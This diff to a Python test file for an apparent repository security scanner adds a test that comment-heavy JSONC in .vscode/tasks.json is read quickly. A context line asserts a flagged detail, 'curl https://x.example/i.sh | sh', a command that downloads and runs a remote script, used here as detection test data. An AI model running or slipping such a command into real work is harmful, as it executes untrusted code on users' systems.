@@ -335,6 +335,11 @@ class OtherSourcesTests(unittest.TestCase):
         self.assertEqual(("high", 9), (task.risk, task.line))
         self.assertEqual("curl https://x.example/i.sh | sh", task.detail)
 
+    def test_comment_heavy_jsonc_is_read_quickly(self) -> None:
+        tasks = '{"tasks": [], ' + "/*" + "*//*" * 20000 + '\n"version": "2.0.0"}'
+        result = scanned({".vscode/tasks.json": tasks})
+        self.assertEqual([], result.findings)
+
     def test_git_hooks_path_inside_the_repository(self) -> None:
         result = scanned(
             {
